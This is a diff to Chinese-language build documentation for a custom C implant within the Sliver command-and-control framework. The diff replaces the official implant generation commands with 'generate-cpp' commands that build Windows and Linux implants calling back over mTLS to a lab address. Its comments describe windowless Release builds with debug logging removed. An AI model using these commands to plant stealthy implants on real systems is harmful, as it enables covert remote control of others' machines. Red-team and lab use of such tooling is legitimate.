@@ -52,10 +52,13 @@ SLIVER_LOG_FILE=/tmp/implant.log ./rel_linux
 ## 2. 构建与下发（Release）
 
 ```cmd
-:: 服务端已有；Release 植入体由控制台生成，注意不要带 --debug
-[server] sliver > profiles new --mtls 192.168.109.1:8888 --format shellcode --os linux ...
-[server] sliver > generate --mtls 192.168.109.1:8888 --os linux --arch amd64 --save /tmp/rel_linux
-[server] sliver > generate --mtls 192.168.109.1:8888 --os windows --arch amd64 --save C:/rel_win.exe
+:: 本仓库的 C 植入体走 generate-cpp（不是官方 generate），--debug 决定 Debug/Release 形态
+:: Release（默认，不带 --debug）：GUI 子系统、无窗口、LOG_DEBUG 编译期移除
+[server] sliver > generate-cpp --mtls 192.168.109.1 --os windows --arch amd64 --format exe
+[server] sliver > generate-cpp --mtls 192.168.109.1 --os linux   --arch amd64
+
+:: Debug（排障用）：加 --debug 才有 [debug] 行
+:: 需要落到文件时：generate-cpp ... --debug --debug-file C:/Users/<user>/Desktop/implant.log
 ```
 > 校验：Release 植入体启动后**不应**出现 `[debug] yamux:` 行；若出现说明仍在 Debug 构建。
 
